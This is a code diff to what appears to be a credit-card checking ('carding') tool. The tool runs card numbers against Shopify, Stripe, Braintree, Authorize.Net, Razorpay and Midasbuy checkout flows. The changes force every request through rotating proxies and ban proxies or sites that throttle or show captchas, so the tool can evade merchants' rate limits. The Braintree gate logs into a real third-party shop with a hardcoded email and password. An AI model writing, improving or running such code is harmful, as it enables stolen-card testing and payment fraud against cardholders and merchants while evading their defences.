@@ -3,11 +3,13 @@
 """
 Gates module — httpx transport + bounded rotation.
 
-Key fixes in this version:
-  * step3/step6 exceptions are SITE issues (retryable), not proxy deaths.
-  * reason field from API is read to distinguish "shop unreachable" vs "proxy dead".
-  * 429 RATE LIMITED : PROXY ERROR → short proxy ban + site ban, not global 300s.
-  * step1:Timeout is ambiguous — reason field decides proxy vs site.
+Current state:
+  * STEP6_THROTTLED / THROTTLED are classified as RATE_LIMIT → proxy ban + rotate.
+  * Proxy is MANDATORY on every API call. Never sent empty.
+  * _pick_proxy can never return None when pool is non-empty.
+  * step3/step6 exceptions are SITE issues, not proxy deaths.
+  * reason field distinguishes "shop unreachable" vs "proxy dead".
+  * 429 RATE LIMITED : PROXY ERROR → short proxy ban + site ban.
 """
 
 import json
@@ -67,10 +69,10 @@ _BAN_LOCK   = threading.Lock()
 
 PROXY_BAN_429_CEILING    = 300
 PROXY_BAN_DEAD_CEILING   = 300
-PROXY_BAN_SHORT_429      = 30     # NEW — per-site 429, brief proxy cooldown
+PROXY_BAN_SHORT_429      = 30
 SITE_BAN_CAPTCHA_CEILING = 300
 SITE_BAN_DEAD_CEILING    = 1800
-SITE_BAN_RATELIMIT       = 180    # NEW — rate-limited sites
+SITE_BAN_RATELIMIT       = 180
 
 
 def _proxy_ban_time_for_pool(pool_size: int, ceiling: int) -> int:
@@ -123,6 +125,7 @@ def _ban_site(s: str, seconds: int) -> None:
 
 def _pick_proxy(pool: List[str], exclude: Optional[set] = None,
                 relax: bool = True) -> Optional[str]:
+    """Return a proxy or None. If pool non-empty and relax=True, NEVER returns None."""
     if not pool:
         return None
     exclude = exclude or set()
@@ -172,24 +175,55 @@ def _pick_site(pool: List[str], exclude: Optional[set] = None,
 
 
 # ============================================================================
+# PROXY GUARANTEE HELPERS
+# ============================================================================
+def _ensure_proxy_pool(all_proxies: Optional[List[str]],
+                       single_proxy: Optional[str]) -> List[str]:
+    if all_proxies:
+        return list(all_proxies)
+    if single_proxy:
+        return [single_proxy]
+    return []
+
+
+def _ensure_proxy(all_proxies: List[str], exclude: Optional[set] = None) -> Optional[str]:
+    if not all_proxies:
+        return None
+    p = _pick_proxy(all_proxies, exclude=exclude, relax=True)
+    if p:
+        return p
+    p = _pick_proxy(all_proxies, exclude=set(), relax=True)
+    if p:
+        return p
+    return random.choice(all_proxies)
+
+
+# ============================================================================
 # TRANSPORT CLASSIFIER
 # ============================================================================
-_RE_429 = re.compile(r'\b429\b|rate[ _-]?limit|too\s+many\s+requests', re.I)
+# _RE_429 now catches STEP6_THROTTLED and bare THROTTLED so the rotation
+# loop bans the proxy and moves to a fresh one.
+_RE_429 = re.compile(
+    r'\b429\b'
+    r'|rate[ _-]?limit'
+    r'|too\s+many\s+requests'
+    r'|step6_throttled'
+    r'|\bthrottled\b'
+    r'|"throttled"',
+    re.I
+)
 
 _RE_CAPTCHA = re.compile(
     r'captcha|challenge_required|cf-chl|cloudflare\s+challenge',
     re.I
 )
 
-# ─── SITE-SIDE ERRORS ───
-# These are the site's fault. Proxy is fine. Ban the site, keep the proxy.
 _RE_DEAD_SITE = re.compile(
     r'\b410\b|cart permalink returned|not a shopify|no product found'
     r'|product not found|shop not found|invalid shop|missing shop',
     re.I
 )
 
-# NEW: step3 / step6 = checkout proposal/ID extraction failed = broken site
 _RE_STEP3_SITE_ERR = re.compile(
     r'step3:exception|step3:timeout|step3:impersonateerror|step3:proxyerror'
     r'|step3:sslerror|step3:connecterror|step3:connectionerror'
@@ -200,10 +234,6 @@ _RE_STEP3_SITE_ERR = re.compile(
     re.I
 )
 
-# ─── PROXY-SIDE ERRORS ───
-# step1:Exception / step1:Timeout = first fetch failed.
-# Reason field decides if it's the proxy or the site.
-# step9/step10 = checkout-phase proxy failure.
 _RE_DEAD_PROXY = re.compile(
     r'impersonate|impersonating|impersonateerror'
     r'|curl:\s*\(56\)|connect tunnel failed|proxy dead|proxy error|proxyerror'
@@ -215,7 +245,6 @@ _RE_DEAD_PROXY = re.compile(
     r'|step1:proxyerror|step9:proxyerror|step10:proxyerror'
     r'|step1:sslerror|step9:sslerror|step10:sslerror'
     r'|step1:connecterror|step9:connectionerror|step10:connectionerror'
-    # NOTE: step3:* / step6:* removed — now handled by _RE_STEP3_SITE_ERR
     r'|product fetch failed'
     r'|all sites failed|all_sites_failed|all attempts exhausted'
     r'|no live site|no-site'
@@ -229,38 +258,35 @@ _RE_SERVICE_TRANSIENT = re.compile(
     re.I
 )
 
+_RE_NO_PROXY = re.compile(r'no[- _]?proxy|no live site', re.I)
+
 
 def _classify(text: str) -> str:
     """
-    Return RATE_LIMIT / CAPTCHA / DEAD_SITE / DEAD_PROXY / SERVICE_ERR / OK.
-
-    Order matters. step3/step6 (site-side) is checked BEFORE proxy-side,
-    because step3:Exception often carries proxy-ish substrings.
+    Return RATE_LIMIT / CAPTCHA / DEAD_SITE / DEAD_PROXY / SERVICE_ERR /
+    NO_PROXY / OK.
     """
     t = text or ''
 
-    # 1) Site-side checkout errors first
+    if _RE_NO_PROXY.search(t):
+        return 'NO_PROXY'
+
     if _RE_STEP3_SITE_ERR.search(t):
         return 'DEAD_SITE'
 
-    # 2) 429 — but "Product fetch failed: 429 RATE LIMITED : PROXY ERROR"
-    #    also matched by DEAD_PROXY. RATE_LIMIT checked first.
+    # STEP6_THROTTLED / THROTTLED / 429 all land here → proxy ban + rotate.
     if _RE_429.search(t):
         return 'RATE_LIMIT'
 
-    # 3) Captcha — site challenge
     if _RE_CAPTCHA.search(t):
         return 'CAPTCHA'
 
-    # 4) Hard site errors (410, cart permalink, no product)
     if _RE_DEAD_SITE.search(t):
         return 'DEAD_SITE'
 
-    # 5) Proxy-side
     if _RE_DEAD_PROXY.search(t):
         return 'DEAD_PROXY'
 
-    # 6) Transient service errors
     if _RE_SERVICE_TRANSIENT.search(t):
         return 'SERVICE_ERR'
 
@@ -310,7 +336,8 @@ _RE_DECLINE_STRICT = re.compile(
     r'|ORDER_PREVENTED|ORDER\s+PREVENTED'
     r'|ORDER_FAILED|ORDER\s+FAILED'
     r'|(?:^|\s)FAILED(?:\s|$)'
-    r'|PAYMENTS_CREDIT_CARD_BASE',
+    r'|PAYMENTS_CREDIT_CARD_BASE'
+    r'|ZIP_INVALID|CARTWATCH|THIS_PAYMENT_HAS_BEEN_BLOCKED',
     re.I
 )
 
@@ -320,7 +347,9 @@ _RE_TRANSPORT_ERR = re.compile(
     r'|ImpersonateError'
     r'|Service timeout|Service temporarily unavailable|Service error'
     r'|ALL_SITES_FAILED|ALL\s+SITES\s+FAILED|all attempts exhausted'
-    r'|no live site|no-site|unable to reach the checker',
+    r'|no live site|no-site|unable to reach the checker'
+    r'|STEP6_THROTTLED|STEP6_NO_SHIPPING|STEP6_UNSETTLED'
+    r'|PROPOSAL_UNSETTLED|THROTTLED',
     re.I
 )
 
@@ -413,16 +442,21 @@ def _scrub(msg: str) -> str:
 
 
 # ============================================================================
-# SHOPIFY API — raw call
+# SHOPIFY API — raw call (PROXY IS MANDATORY)
 # ============================================================================
 _API_CONCURRENCY = 200
 _api_sem = threading.BoundedSemaphore(_API_CONCURRENCY)
 
 
 def _shopify_api_raw(site_url: str, cc: str, proxy: Optional[str]) -> Dict[str, Any]:
-    params = {'site': site_url, 'cc': cc}
-    if proxy:
-        params['proxy'] = proxy
+    if not proxy:
+        return {'Response': 'No proxy available (proxy is required)',
+                'status': 'ERROR',
+                'gateway': 'Shopify', 'price': '0.00',
+                'site': site_url, 'reason': 'no-proxy',
+                'raw_response': 'no-proxy'}
+
+    params = {'site': site_url, 'cc': cc, 'proxy': proxy}
 
     try:
         resp = _HTTP.get(SHOPIFY_API_ENDPOINT, params=params)
@@ -475,27 +509,36 @@ def _tried_pairs_set(tried: set, kind: str) -> set:
 
 
 # ============================================================================
-# CHECK_SHOPIFY_API — rotation loop with reason-aware classification
+# CHECK_SHOPIFY_API — rotation loop, proxy MANDATORY
 # ============================================================================
 def check_shopify_api(site_url: str, cc: str, proxy: Optional[str] = None,
                       all_proxies: Optional[List[str]] = None,
                       all_sites: Optional[List[str]] = None,
                       max_attempts: int = 3) -> Dict[str, Any]:
-    """
-    Rotating single-card check.
-    Reads both Response text AND reason field to correctly attribute failures.
-    """
     max_attempts = max(1, int(max_attempts))
 
     _api_sem.acquire()
     try:
-        pool_size = len(all_proxies) if all_proxies else (1 if proxy else 0)
+        proxies_pool = _ensure_proxy_pool(all_proxies, proxy)
+
+        if not proxies_pool:
+            return {
+                'Response': 'No proxy available (proxy is required by API)',
+                'status': 'ERROR',
+                'gateway': 'Shopify',
+                'price': '0.00',
+                'site': site_url,
+                'reason': 'no-proxy',
+                'raw_response': 'no-proxy',
+            }
+
+        pool_size = len(proxies_pool)
         proxy_ban_429  = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_429_CEILING)
         proxy_ban_dead = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_DEAD_CEILING)
 
         tried_pairs = set()
         cur_site  = site_url
-        cur_proxy = proxy
+        cur_proxy = proxy if proxy in proxies_pool else None
 
         last_result: Optional[Dict[str, Any]] = None
 
@@ -506,13 +549,21 @@ def check_shopify_api(site_url: str, cc: str, proxy: Optional[str] = None,
             sites_pool = [cur_site]
 
         for attempt in range(max_attempts):
-            if all_proxies:
-                if cur_proxy is None or _proxy_banned(cur_proxy):
-                    cur_proxy = _pick_proxy(
-                        all_proxies, exclude=_tried_pairs_set(tried_pairs, 'proxy')
-                    )
-                if cur_proxy is None:
-                    cur_proxy = _pick_proxy(all_proxies, relax=True)
+            if cur_proxy is None or _proxy_banned(cur_proxy):
+                cur_proxy = _ensure_proxy(
+                    proxies_pool,
+                    exclude=_tried_pairs_set(tried_pairs, 'proxy')
+                )
+            if cur_proxy is None:
+                return {
+                    'Response': 'No proxy available (rotation exhausted)',
+                    'status': 'ERROR',
+                    'gateway': 'Shopify',
+                    'price': '0.00',
+                    'site': site_url,
+                    'reason': 'no-proxy',
+                    'raw_response': 'no-proxy',
+                }
 
             if sites_pool:
                 if cur_site is None or _site_banned(cur_site):
@@ -546,24 +597,24 @@ def check_shopify_api(site_url: str, cc: str, proxy: Optional[str] = None,
             reason    = str(result.get('reason', '')).lower()
             status    = result.get('status', 'ERROR')
 
-            # Real gateway answer → return
             if status in ('APPROVED', 'DECLINED'):
                 if _classify(resp_text) == 'OK':
                     return result
 
             cls = _classify(resp_text)
 
-            # ── SITE-SIDE: step3/step6 errors, cart permalink 410, no product ──
+            if cls == 'NO_PROXY':
+                cur_proxy = _ensure_proxy(proxies_pool, exclude=set())
+                if cur_proxy is None:
+                    return result
+                continue
+
             if cls == 'DEAD_SITE':
                 _ban_site(cur_site, SITE_BAN_DEAD_CEILING)
                 cur_site = None
                 continue
 
-            # ── RATE LIMIT: distinguish per-site 429 from real proxy 429 ──
             if cls == 'RATE_LIMIT':
-                # "Product fetch failed: 429 RATE LIMITED : PROXY ERROR"
-                # means the SITE rate-limited this proxy. Ban site briefly,
-                # short-cooldown proxy, keep proxy in pool.
                 if 'product fetch failed' in reason or 'rate limited : proxy error' in resp_text.lower():
                     _ban_site(cur_site, SITE_BAN_RATELIMIT)
                     if cur_proxy:
@@ -571,32 +622,26 @@ def check_shopify_api(site_url: str, cc: str, proxy: Optional[str] = None,
                     cur_proxy = None
                     cur_site  = None
                     continue
-                # Genuine proxy-side 429
                 if cur_proxy:
                     _ban_proxy(cur_proxy, proxy_ban_429)
                 cur_proxy = None
                 continue
 
-            # ── CAPTCHA: site challenge ──
             if cls == 'CAPTCHA':
                 _ban_site(cur_site, SITE_BAN_CAPTCHA_CEILING)
                 cur_site = None
                 continue
 
-            # ── DEAD_PROXY: read reason to confirm proxy vs site ──
             if cls == 'DEAD_PROXY':
-                # "step1:Timeout | shop unreachable" → actually a site issue
                 if 'shop unreachable' in reason or 'retryable' in reason:
                     _ban_site(cur_site, SITE_BAN_DEAD_CEILING)
                     cur_site = None
                     continue
-                # "step1:Timeout | proxy dead" or actual transport failures
                 if cur_proxy:
                     _ban_proxy(cur_proxy, proxy_ban_dead)
                 cur_proxy = None
                 continue
 
-            # ── SERVICE_ERR: transient API-side ──
             if cls == 'SERVICE_ERR':
                 if cur_proxy:
                     _ban_proxy(cur_proxy, proxy_ban_dead)
@@ -604,7 +649,6 @@ def check_shopify_api(site_url: str, cc: str, proxy: Optional[str] = None,
                 cur_site  = None
                 continue
 
-            # ── Unknown → rotate everything ──
             cur_proxy = None
             cur_site  = None
             continue
@@ -639,7 +683,7 @@ def process_shopify_api_response(api_response: Dict[str, Any],
 
 
 # ============================================================================
-# GENERIC CARD-API CALLER
+# GENERIC CARD-API CALLER — proxy mandatory
 # ============================================================================
 def _call_self_api(endpoint: str, cc: str, proxy: Optional[str] = None,
                    all_proxies: Optional[List[str]] = None,
@@ -648,20 +692,24 @@ def _call_self_api(endpoint: str, cc: str, proxy: Optional[str] = None,
     headers = {"X-API-Key": "novaop"}
 
     max_attempts = max(1, int(max_attempts))
-    pool_size = len(all_proxies) if all_proxies else (1 if proxy else 0)
+    proxies_pool = _ensure_proxy_pool(all_proxies, proxy)
+    if not proxies_pool:
+        return f"{endpoint}: no proxy available", "ERROR"
+
+    pool_size = len(proxies_pool)
     ban_429   = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_429_CEILING)
     ban_dead  = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_DEAD_CEILING)
 
-    cur_proxy = proxy
+    cur_proxy = proxy if proxy in proxies_pool else None
     last_error = None
 
     for _ in range(max_attempts):
-        if all_proxies and (cur_proxy is None or _proxy_banned(cur_proxy)):
-            cur_proxy = _pick_proxy(all_proxies, relax=True)
+        if cur_proxy is None or _proxy_banned(cur_proxy):
+            cur_proxy = _ensure_proxy(proxies_pool)
+        if cur_proxy is None:
+            return f"{endpoint}: no proxy available", "ERROR"
 
-        params = {'cc': cc}
-        if cur_proxy:
-            params['proxy'] = cur_proxy
+        params = {'cc': cc, 'proxy': cur_proxy}
 
         try:
             resp = _HTTP_API.get(url, params=params, headers=headers,
@@ -697,13 +745,14 @@ def _call_self_api(endpoint: str, cc: str, proxy: Optional[str] = None,
 
         except Exception as e:
             last_error = f"{endpoint} error: {str(e)[:80]}"
+            cur_proxy = None
             continue
 
     return last_error or f"{endpoint} exhausted", "ERROR"
 
 
 # ============================================================================
-# STRIPE AUTH
+# STRIPE AUTH — proxy mandatory
 # ============================================================================
 def check_stripe_auth(cc: str, proxy: Optional[str] = None,
                       all_proxies: Optional[List[str]] = None,
@@ -712,20 +761,24 @@ def check_stripe_auth(cc: str, proxy: Optional[str] = None,
     headers = {"X-API-Key": "novaop"}
 
     max_attempts = max(1, int(max_attempts))
-    pool_size = len(all_proxies) if all_proxies else (1 if proxy else 0)
+    proxies_pool = _ensure_proxy_pool(all_proxies, proxy)
+    if not proxies_pool:
+        return "Stripe Auth: no proxy available", "ERROR"
+
+    pool_size = len(proxies_pool)
     ban_429   = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_429_CEILING)
     ban_dead  = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_DEAD_CEILING)
 
-    cur_proxy = proxy
+    cur_proxy = proxy if proxy in proxies_pool else None
     last_error = None
 
     for _ in range(max_attempts):
-        if all_proxies and (cur_proxy is None or _proxy_banned(cur_proxy)):
-            cur_proxy = _pick_proxy(all_proxies, relax=True)
+        if cur_proxy is None or _proxy_banned(cur_proxy):
+            cur_proxy = _ensure_proxy(proxies_pool)
+        if cur_proxy is None:
+            return "Stripe Auth: no proxy available", "ERROR"
 
-        params = {'cc': cc}
-        if cur_proxy:
-            params['proxy'] = cur_proxy
+        params = {'cc': cc, 'proxy': cur_proxy}
 
         try:
             resp = _HTTP_API.get(url, params=params, headers=headers,
@@ -762,13 +815,14 @@ def check_stripe_auth(cc: str, proxy: Optional[str] = None,
 
         except Exception as e:
             last_error = f"Stripe Auth error: {str(e)[:80]}"
+            cur_proxy = None
             continue
 
     return last_error or "Stripe Auth exhausted", "ERROR"
 
 
 # ============================================================================
-# STRIPE CHARGE
+# STRIPE CHARGE — proxy mandatory
 # ============================================================================
 def check_stripe_charge(cc: str, proxy: Optional[str] = None,
                         all_proxies: Optional[List[str]] = None,
@@ -777,20 +831,24 @@ def check_stripe_charge(cc: str, proxy: Optional[str] = None,
     headers = {"X-API-Key": "novaop"}
 
     max_attempts = max(1, int(max_attempts))
-    pool_size = len(all_proxies) if all_proxies else (1 if proxy else 0)
+    proxies_pool = _ensure_proxy_pool(all_proxies, proxy)
+    if not proxies_pool:
+        return "Stripe Charge: no proxy available", "ERROR"
+
+    pool_size = len(proxies_pool)
     ban_429   = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_429_CEILING)
     ban_dead  = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_DEAD_CEILING)
 
-    cur_proxy = proxy
+    cur_proxy = proxy if proxy in proxies_pool else None
     last_error = None
 
     for _ in range(max_attempts):
-        if all_proxies and (cur_proxy is None or _proxy_banned(cur_proxy)):
-            cur_proxy = _pick_proxy(all_proxies, relax=True)
+        if cur_proxy is None or _proxy_banned(cur_proxy):
+            cur_proxy = _ensure_proxy(proxies_pool)
+        if cur_proxy is None:
+            return "Stripe Charge: no proxy available", "ERROR"
 
-        params = {'cc': cc}
-        if cur_proxy:
-            params['proxy'] = cur_proxy
+        params = {'cc': cc, 'proxy': cur_proxy}
 
         try:
             resp = _HTTP_API.get(url, params=params, headers=headers,
@@ -826,6 +884,7 @@ def check_stripe_charge(cc: str, proxy: Optional[str] = None,
 
         except Exception as e:
             last_error = f"Stripe Charge error: {str(e)[:80]}"
+            cur_proxy = None
             continue
 
     return last_error or "Stripe Charge exhausted", "ERROR"
@@ -879,9 +938,11 @@ def check_braintree_b3(cc: str, proxy: Optional[str] = None) -> Tuple[str, str]:
         yy = "20" + yy
     ua = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
     proxy_url = normalise_proxy(proxy)
+    if not proxy_url:
+        return "Braintree: no proxy available", "ERROR"
     s = None
     try:
-        s = httpx.Client(proxies=proxy_url, verify=False, timeout=30.0) if proxy_url else httpx.Client(verify=False, timeout=30.0)
+        s = httpx.Client(proxies=proxy_url, verify=False, timeout=30.0)
         resp = s.get('https://unclejimswormfarm.com/my-account/', headers={'User-Agent': ua})
         login_nonce = re.search(r'name="woocommerce-login-nonce" value="(.*?)"', resp.text).group(1)
         login_data = (f'username=shamon843738@gmail.com&password=shamon843738@gmail.com'
@@ -954,7 +1015,9 @@ def check_authorize_net(cc: str, proxy: Optional[str] = None) -> Tuple[str, str]
         yy = yy.split("20")[1]
     ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
     proxy_url = normalise_proxy(proxy)
-    s = httpx.Client(proxies=proxy_url, verify=False, timeout=30.0) if proxy_url else httpx.Client(verify=False, timeout=30.0)
+    if not proxy_url:
+        return "Authorize.Net: no proxy available", "ERROR"
+    s = httpx.Client(proxies=proxy_url, verify=False, timeout=30.0)
     try:
         token_url = 'https://api2.authorize.net/xml/v1/request.api'
         token_data = {"securePaymentContainerRequest": {"merchantAuthentication": {
@@ -1012,7 +1075,7 @@ def check_authorize_net(cc: str, proxy: Optional[str] = None) -> Tuple[str, str]
 
 
 # ============================================================================
-# RAZORPAY
+# RAZORPAY — proxy mandatory
 # ============================================================================
 def check_razorpay(cc: str, proxy: Optional[str] = None,
                    site: Optional[str] = None,
@@ -1023,20 +1086,24 @@ def check_razorpay(cc: str, proxy: Optional[str] = None,
     site_id = hashlib.md5(site.encode()).hexdigest()[:5]
 
     max_attempts = max(1, int(max_attempts))
-    pool_size = len(all_proxies) if all_proxies else (1 if proxy else 0)
-    ban_429  = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_429_CEILING)
-    ban_dead = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_DEAD_CEILING)
+    proxies_pool = _ensure_proxy_pool(all_proxies, proxy)
+    if not proxies_pool:
+        return f"Razorpay: no proxy available [ID: {site_id}]", "ERROR"
 
-    cur_proxy = proxy
+    pool_size = len(proxies_pool)
+    ban_429   = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_429_CEILING)
+    ban_dead  = _proxy_ban_time_for_pool(pool_size, PROXY_BAN_DEAD_CEILING)
+
+    cur_proxy = proxy if proxy in proxies_pool else None
     last_error = None
 
     for attempt in range(max_attempts):
-        if all_proxies and (cur_proxy is None or _proxy_banned(cur_proxy)):
-            cur_proxy = _pick_proxy(all_proxies, relax=True)
+        if cur_proxy is None or _proxy_banned(cur_proxy):
+            cur_proxy = _ensure_proxy(proxies_pool)
+        if cur_proxy is None:
+            return f"Razorpay: no proxy available [ID: {site_id}]", "ERROR"
 
-        params = {'cc': cc, 'site': site}
-        if cur_proxy:
-            params['proxy'] = cur_proxy
+        params = {'cc': cc, 'site': site, 'proxy': cur_proxy}
         headers = {"X-API-Key": RAZORPAY_API_KEY}
 
         try:
@@ -1044,6 +1111,7 @@ def check_razorpay(cc: str, proxy: Optional[str] = None,
                                  timeout=httpx.Timeout(60.0, connect=15.0))
             if resp.status_code != 200:
                 last_error = (f"API error (HTTP {resp.status_code}) [ID: {site_id}]", "ERROR")
+                cur_proxy = None
                 continue
             data = resp.json()
             if 'error' in data:
@@ -1080,6 +1148,7 @@ def check_razorpay(cc: str, proxy: Optional[str] = None,
             last_error = (f"Razorpay timeout (60s) [ID: {site_id}]", "ERROR")
         except Exception as e:
             last_error = (f"Razorpay API error: {str(e)[:40]} [ID: {site_id}]", "ERROR")
+            cur_proxy = None
 
     return last_error or (f"Razorpay: no attempt succeeded [ID: {site_id}]", "ERROR")
 
@@ -1092,8 +1161,10 @@ check_razorpay_api = check_razorpay
 # ============================================================================
 @with_retries(max_attempts=2)
 def check_midasbuy(cc: str, proxy: Optional[str] = None) -> Tuple[str, str]:
+    if not proxy:
+        return "Midasbuy: no proxy available", "ERROR"
     try:
-        params = {'cc': cc}
+        params = {'cc': cc, 'proxy': proxy}
         resp = _HTTP_API.get(MIDASBUY_API, params=params,
                              timeout=httpx.Timeout(60.0, connect=15.0))
         resp.raise_for_status()
